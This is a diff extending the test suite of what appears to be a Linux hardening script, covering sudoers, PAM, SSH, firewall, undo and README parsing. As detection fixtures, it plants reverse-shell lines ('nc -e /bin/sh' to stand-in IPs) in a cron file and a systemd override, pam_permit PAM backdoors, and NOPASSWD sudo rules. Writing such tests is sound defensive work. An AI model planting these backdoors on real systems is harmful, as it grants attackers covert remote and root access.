@@ -38,7 +38,8 @@ packages)
   check "a normal purge still works" no pkg_installed hydra
   check "...and is reported" out '^\[FIXED\].*hydra'
   setsid bash -c 'source "$0"; setup_colors; init_workdir; MODE=apply; remove_packages netcat-openbsd' "$S" > /tmp/out 2>&1 </dev/null
-  check "metapackages are not removed without a yes" pkg_installed ubuntu-minimal
+  if apt-cache show ubuntu-minimal >/dev/null 2>&1; then check "metapackages are not removed without a yes" pkg_installed ubuntu-minimal; fi
+  for p in gnome gnome-games task-gnome-desktop cinnamon-desktop-environment mint-meta-core; do check "$p counts as a metapackage" grep -qE "$META_PKG_RE" <<< "$p"; done
   for p in python3-impacket aptitude bash-completion; do check "$p is not mistaken for a protected package" no grep -qE "$PROTECTED_PKG_RE" <<< "$p"; done
   for p in python3 python3.12 apt sudo linux-image-6.8.0-1-generic; do check "$p is protected" grep -qE "$PROTECTED_PKG_RE" <<< "$p"; done
   ;;
@@ -63,6 +64,8 @@ backdoors-mawk|backdoors-gawk)
   check "--undo restores .bashrc" grep -q '^nc -lvp 6666' /home/bob/.bashrc
   ;;
 sudoers)
+  rm -f /etc/sudoers.d/mint*   # Mint's own rules are allowed to stay (see "distro"), but would confuse this test
+  echo 'alice:Good!Pass2026x' | chpasswd -c SHA512   # without one NOPASSWD would stay (see "lockout")
   conf ssh; mkdir /opt/x
   echo "#$(id -u bob) ALL=(ALL) NOPASSWD: ALL" > /etc/sudoers.d/a_uid
   echo 'bob ALL=(ALL) NOPASSWD: /usr/bin/id, NOPASSWD: /usr/bin/vim' > /etc/sudoers.d/b_double
@@ -77,6 +80,11 @@ sudoers)
   check "outside include is reported" out 'unusual place: /opt/x/inc'
   run 'Comment out unexpected' --apply --only sudoers
   check "bob has no sudo rights" grep -q 'not allowed to run sudo' < <(sudo -l -U bob)
+  printf 'User_Alias ADMINS = root, alice\nUser_Alias MIX = alice, bob\nADMINS ALL=(ALL) ALL\nMIX ALL=(ALL) ALL\n' > /etc/sudoers.d/e_alias; chmod 440 /etc/sudoers.d/e_alias
+  cp /tmp/out /tmp/out1; run 'Comment out unexpected' --apply --only sudoers
+  check "an alias with authorized admins keeps working" grep -q '^ADMINS' /etc/sudoers.d/e_alias
+  check "...and an unauthorized member is reported" out "HIGH.*'MIX'.*bob"
+  rm /etc/sudoers.d/e_alias; mv /tmp/out1 /tmp/out
   check "no made-up rules" test "$(grep -c "^\[FIXED\].*rule for 'bob'" /tmp/out)" = 4
   check "visudo accepts the result" visudo -c
   ;;
@@ -113,10 +121,14 @@ users)
 passwords)
   conf ssh; echo 'alice:Good!Pass2026x' | chpasswd -c SHA512
   run 'NOPE' --audit --only passwords
+  check "stock common-auth is accepted" no out 'does not insist'
   check "stock PAM files give no backdoor alarm" no out 'possible backdoor|review for backdoor'
   sed -i '1i auth sufficient pam_permit.so' /etc/pam.d/lightdm
   run 'NOPE' --audit --only passwords
   check "a real pam_permit backdoor is still found" out 'possible backdoor.*lightdm'
+  cp /etc/pam.d/common-auth /tmp/ca; echo 'auth sufficient pam_unix.so' > /etc/pam.d/common-auth
+  run 'NOPE' --audit --only passwords; check "'sufficient' as the only password check is reported" out 'CRITICAL.*does not insist'
+  cat /tmp/ca > /etc/pam.d/common-auth
   run 'Install|Harden|Configure|nullok|chage' --apply --only passwords
   cp /etc/pam.d/common-auth /etc/pam.d/zz
   login() { printf '%s\n' "$1" | pamtester zz alice authenticate; }
@@ -171,6 +183,108 @@ files)
   bash "$S" --undo "$(last_run)" --no-color </dev/null >/dev/null
   check "--undo brings the media back" grep -q keep /home/bob/song.mp3
   ;;
+truth)
+  load; MODE=apply; F=/tmp/out
+  EDIT_ERR=0; try false; finding FIXED "x" > $F; check "a failed change is not called FIXED" out '^\[WARN\].*NOT'
+  finding FIXED "y" > $F; check "the next good change is" out '^\[FIXED\]'
+  ( BACKUP_DIR=/proc/nope; set_kv_file /etc/login.defs ZZTEST " " 1 ) > $F 2>&1; check "no backup, no edit" no grep -q ZZTEST /etc/login.defs
+  check "...and the run stops" out 'Could not back up'
+  finding INFO $'a\n[FIXED] fake' > $F; check "a file name cannot fake a second message" test "$(wc -l < $F)" = 1
+  conf ssh
+  echo 'account sufficient pam_permit.so' >> /etc/pam.d/common-account
+  run 'pam_permit' --apply --only passwords
+  check "PAM backdoor in an account line is removed" no grep -qE '^account[[:space:]]+sufficient' /etc/pam.d/common-account
+  printf 'PermitRootLogin=yes\nPermitEmptyPasswords=yes\nMatch Address 0.0.0.0/0\n PermitRootLogin=yes\n' > /etc/ssh/sshd_config
+  run NOPE --audit --only ssh
+  check "sshd_config with Key=value is understood" out 'root login'
+  check "...in Match blocks too" out 'Match block'
+  printf 'Include /etc/ssh/extra.conf\nUsePAM yes\n' > /etc/ssh/sshd_config; echo 'PermitEmptyPasswords yes' > /etc/ssh/extra.conf; mkdir -p /run/sshd
+  run 'Harden /etc/ssh' --apply --only ssh
+  check "a setting from another included file is not called FIXED" out '^\[HIGH\].*PermitEmptyPasswords=yes'
+  check "...no FIXED" no out '^\[FIXED\].*Hardened'
+  for i in $(seq 70); do : > "/home/bob/w$i"; done; chmod 666 /home/bob/w*
+  run 'world-writable bit' --apply --only permissions
+  check "all 70 world-writable files are fixed" test "$(find /home/bob -perm -0002 -type f | wc -l)" = 0
+  ;;
+hooks)
+  conf ssh; mkdir -p /etc/systemd/system/ssh.service.d
+  C="$(dpkg-query -W -f='${Conffiles}\n' | awk '$1 ~ "^/etc/cron.daily/" {print $1; exit}')"
+  echo 'nc -e /bin/sh 1.2.3.4 9' >> "$C"
+  printf '[Service]\nExecStartPre=/bin/nc -e /bin/sh 6.6.6.6 1\n' > /etc/systemd/system/ssh.service.d/o.conf
+  run 'suspicious line' --apply --only backdoors
+  check "backdoor in a packaged cron file ($C) is disabled" no grep -qE '^nc ' "$C"
+  check "backdoor in a systemd override is disabled" no grep -qE '^ExecStartPre' /etc/systemd/system/ssh.service.d/o.conf
+  ;;
+lockout)
+  useradd -m -u 900 -s /bin/bash carol; usermod -aG sudo carol; echo 'root:Root!Pass2026x' | chpasswd -c SHA512
+  echo 'carol ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/90-cloud; chmod 440 /etc/sudoers.d/90-cloud
+  printf 'AUTHORIZED_ADMINS="carol alice"\nAUTHORIZED_USERS="bob"\nCRITICAL_SERVICES="ssh"' > /root/t.conf   # no final newline
+  export SUDO_USER=carol; run NOPE --apply --yes --only users,sudoers
+  check "admin without a password keeps sudo" su carol -c 'sudo -n true'
+  check "root is not locked then" grep -q '^root:\$' /etc/shadow
+  check "admin with a low UID keeps the shell" grep -qE '^carol:.*:/bin/bash$' /etc/passwd
+  check "last config line without a newline is read" out 'Critical Services: +ssh'
+  echo 'Defaults:carol !authenticate' > /etc/sudoers.d/91-x; chmod 440 /etc/sudoers.d/91-x; sed -i 's/NOPASSWD://' /etc/sudoers.d/90-cloud
+  run NOPE --apply --yes --only sudoers; check "...also when the rule is !authenticate" su carol -c 'sudo -n true'
+  rm /etc/sudoers.d/91-x; echo 'carol ALL=(ALL) NOPASSWD:ALL' > /etc/sudoers.d/90-cloud
+  echo 'carol:Good!Pass2026x' | chpasswd -c SHA512
+  run NOPE --apply --yes --only sudoers; check "...and while another admin (alice) has none" out 'no password is set for: alice'
+  echo 'alice:Good!Pass2026x' | chpasswd -c SHA512; run NOPE --apply --yes --only users,sudoers
+  check "with a password, NOPASSWD is removed" no grep -qE '^[^#]*NOPASSWD' /etc/sudoers.d/90-cloud
+  unset SUDO_USER; mkdir -p /run/sshd; /usr/sbin/sshd; printf 'AUTHORIZED_ADMINS="alice"\n' > /root/t.conf
+  run NOPE --apply --yes --only firewall
+  check "--yes does not close a running SSH without asking" out 'Enforce UFW.*\[y/N\]'
+  ;;
+undo)
+  conf ssh; chmod 755 /home/alice; mkdir /opt/ww; chmod 777 /opt/ww; echo x > /opt/ww/f; chmod 666 /opt/ww/f
+  T=$'/home/bob/my\tsong.mp3'; echo tab > "$T"; mkdir -p $'/home/bob/a\n/usr/local/keep' /usr/local/keep; echo x > $'/home/bob/a\n/usr/local/keep/x.mp3'; echo keep > /usr/local/keep/x.mp3
+  snap() { { find /etc /home /opt /usr/local -printf '%m %u:%g %p\n'; find /etc /home /opt /usr/local -type f -exec md5sum {} +; } | grep -vE '/etc/(passwd|shadow|group|gshadow)-$' | sort; }
+  snap > /tmp/a
+  run '^(?!.*(purge|upgrade|authorized_keys)).*$' --apply --only passwords,sudoers,permissions,ssh,files,desktop
+  check "(changes were made)" out 'FIXED: [1-9]'
+  check "a newline in a name does not delete another file" test -e /usr/local/keep/x.mp3
+  check "media with a newline in its name is deleted" no test -e $'/home/bob/a\n/usr/local/keep/x.mp3'
+  bash "$S" --undo "$(last_run)" --no-color </dev/null > /tmp/undo; snap > /tmp/b
+  check "--undo brings back every file, mode and owner" diff /tmp/a /tmp/b
+  diff /tmp/a /tmp/b | head -8
+  for o in --undo --config --only; do timeout 5 bash "$S" $o >/dev/null 2>&1; check "$o without a value stops at once" test $? = 1; done
+  bash "$S" --undo ../../etc >/dev/null 2>&1; check "--undo refuses a path" test $? = 1
+  ;;
+distro)
+  load; . /etc/os-release
+  check "a country mirror counts" has_suite bookworm 'deb http://ftp.us.debian.org/debian bookworm main contrib'
+  check "bookworm-updates is not bookworm" no has_suite bookworm 'deb http://deb.debian.org/debian bookworm-updates main'
+  check "Docker's own repository is not Debian" no has_suite bookworm 'deb https://download.docker.com/linux/debian bookworm stable'
+  check "a line with options counts" has_suite jammy-security 'deb [arch=amd64] http://security.ubuntu.com/ubuntu/ jammy-security main restricted'
+  check "Suites: lines count" has_suite bookworm-updates 'Suites: bookworm bookworm-updates'
+  conf ssh; sum() { cat /etc/apt/sources.list /etc/apt/sources.list.d/* 2>/dev/null | md5sum; }; b="$(sum)"
+  run 'repo' --apply --only updates
+  check "$ID: stock package sources are left alone" test "$b" = "$(sum)"
+  b="$(cat /etc/sudoers.d/* | md5sum)"; run 'Sanitize|unexpected' --apply --only sudoers
+  check "$ID: stock sudoers files are left alone" test "$b" = "$(cat /etc/sudoers.d/* | md5sum)"
+  check "$ID: no HIGH or CRITICAL there" no out '^\[(HIGH|CRITICAL)'
+  ;;
+purge)
+  conf ssh; echo mine > /etc/apache2/sites-available/shop.conf; F="$(find /etc/dovecot -type f | wc -l)"
+  n() { find /etc/apache2 /etc/dovecot 2>/dev/null | wc -l; }; b="$(n)"
+  load; MODE=apply; ask_yes_no() { return 0; }; remove_packages apache2 dovecot-core > /tmp/out
+  check "(plant) the packages are gone" no pkg_installed apache2
+  check "(plant) their configuration is gone" test "$(n)" -lt "$b"
+  ( run_undo "$RUN_ID" ) > /tmp/undo 2>&1
+  check "--undo brings back /etc/apache2, also next to a file of your own" test "$(find /etc/apache2 -name apache2.conf | wc -l)" = 1
+  check "--undo brings back /etc/dovecot" test "$(find /etc/dovecot -type f 2>/dev/null | wc -l)" = "$F"
+  check "nothing is missing" test "$(n)" = "$b"
+  ;;
+firewall)
+  conf ssh; check "(before) UFW is off" grep -q '^ENABLED=no' /etc/ufw/ufw.conf
+  run 'Enforce UFW' --apply --only firewall
+  check "UFW is on" grep -q 'Status: active' < <(ufw status)
+  check "incoming traffic is blocked" grep -q 'Default: deny (incoming)' < <(ufw status verbose)
+  check "SSH stays open" grep -qE '^22/tcp +ALLOW' < <(ufw status)
+  bash "$S" --undo "$(last_run)" --no-color </dev/null > /tmp/undo
+  check "--undo turns UFW off again" grep -q 'Status: inactive' < <(ufw status)
+  check "--undo removes the rules" no grep -q '22/tcp' < <(ufw show added)
+  ;;
 unit)
   load; MODE=apply
   is() { [[ "$1" == "$2" ]]; }
@@ -192,10 +306,31 @@ H
   for s in nginx proftpd postgresql; do check "$s is not protected by accident" no is_critical_service $s; done
   A="22/tcp 80/tcp 443/tcp"
   for r in 'ufw allow 22/tcp' 'ufw allow 80,443/tcp' 'ufw allow from 10.0.0.0/8 to any port 22 proto tcp' 'ufw allow OpenSSH' "ufw allow 'Apache Full'"; do check "firewall rule expected: $r" ufw_rule_expected "$r" "$A"; done
-  for r in 'ufw allow 2222/tcp' 'ufw allow 8080/tcp' 'ufw allow 22,4444/tcp' 'ufw allow 6000:6010/tcp' 'ufw allow from 6.6.6.6' 'ufw allow Samba' 'ufw route allow 4444'; do check "firewall rule reported: $r" no ufw_rule_expected "$r" "$A"; done
+  for r in 'ufw allow 2222/tcp' 'ufw allow 8080/tcp' 'ufw allow 22,4444/tcp' 'ufw allow 6000:6010/tcp' 'ufw allow from 6.6.6.6' 'ufw allow Samba' 'ufw route allow 4444' "ufw allow 4444 comment 'for port 22'"; do check "firewall rule reported: $r" no ufw_rule_expected "$r" "$A"; done
+  cat > /tmp/t.html <<'H'
+<h2>Authorized Administrators</h2><table><tr><th>Username</th><th>Password</th></tr><tr><td>jim</td><td>x1!</td></tr><tr><td>pam</td><td>Secret9</td></tr></table>
+<h2>Authorized Users</h2><table><tr><td>dwight</td><td>Sales</td></tr></table>
+<h3>Critical Services</h3><ul><li>Domain Name Service</li><li>File sharing</li><li>The company needs these:</li></ul>
+H
+  parse_readme_file /tmp/t.html
+  check "README tables" is "$AUTHORIZED_ADMINS|$AUTHORIZED_USERS" "jim pam|dwight"
+  printf '<h3>Authorized Administrators</h3>\n<table>\n<tr>\n <th>\n  Name</th>\n <th>Password</th>\n</tr>\n<tr>\n <td><p>jim</p></td>\n <td>hunter2</td>\n</tr>\n</table>\n<h3>Critical Services</h3><ul>\n<li>Domain Name Service</li>\n<li>File sharing</li></ul>' > /tmp/m.html
+  parse_readme_file /tmp/m.html; check "README tables over several lines: no passwords as users" is "$AUTHORIZED_ADMINS|$AUTHORIZED_USERS" "jim|"
+  printf '<table><tr><td>\n<h3>Authorized Administrators</h3><pre>\nalice (you)\n\tpassword: abc\ncarol\n</pre>\n<h3>Critical Services</h3><ul>\n<li>Domain Name Service</li>\n<li>File sharing</li></ul></td></tr></table>' > /tmp/l.html
+  parse_readme_file /tmp/l.html; check "README inside a layout table" is "$AUTHORIZED_ADMINS" "alice carol"
+  for s in bind9 samba; do check "$s is recognised from a description" is_critical_service $s; done
   HAS_SYSTEMD=1
   systemctl() { case "$1" in is-active) [[ "$3" == mysql ]] ;; restart) echo "$2" >> /tmp/restarted ;; esac; }
   restart_active /tmp/x mariadb mysql
+  check "no SSH connection here" is "$(env -u SSH_CONNECTION bash -c 'source "$1"; in_ssh || echo none' x "$S")" none
+  cp /bin/bash /tmp/sshd; check "SSH is noticed without SSH_CONNECTION (sudo, su)" is "$(env -u SSH_CONNECTION /tmp/sshd -c 'source "$1"; in_ssh && echo found' x "$S")" found
+  printf 'AUTHORIZED_ADMINS="alice"   # the captain\r\nAUTHORIZED_USERS=bob # member\nCRITICAL_SERVICES="ssh, apache2"' > /tmp/c.conf
+  load_config_file /tmp/c.conf; check "comments after config values are ignored" is "$AUTHORIZED_ADMINS|$AUTHORIZED_USERS|$CRITICAL_SERVICES" "alice|bob|ssh apache2"
+  printf 'AUTHORIZED_ADMINS="ali;ce"\n' > /tmp/c.conf; bash "$S" --audit --config /tmp/c.conf --only users > /tmp/out 2>&1; check "a name that cannot be right stops the run" out 'not a user name'
+  printf 'NEW_PASSWORD="Str0ng!Pa"ss#9x"\n' > /tmp/c.conf; load_config_file /tmp/c.conf; check "a password with a quote and # is read whole" is "$NEW_PASSWORD" 'Str0ng!Pa"ss#9x'
+  printf 'last line' > /tmp/l; end_line /tmp/l; echo new >> /tmp/l; check "adding to a file without a final newline" test "$(wc -l < /tmp/l)" = 2
+  systemctl() { [[ "$1" == is-enabled ]] && echo alias; }
+  check "an alias unit does not count as enabled" no unit_enabled nfs-kernel-server
   check "MySQL is restarted when MariaDB is absent" grep -qx mysql /tmp/restarted
   echo one > /tmp/exists; record_created_file /tmp/exists
   check "undo will not delete a file that already existed" no grep -q $'^CREATED\t/tmp/exists' "$MANIFEST"
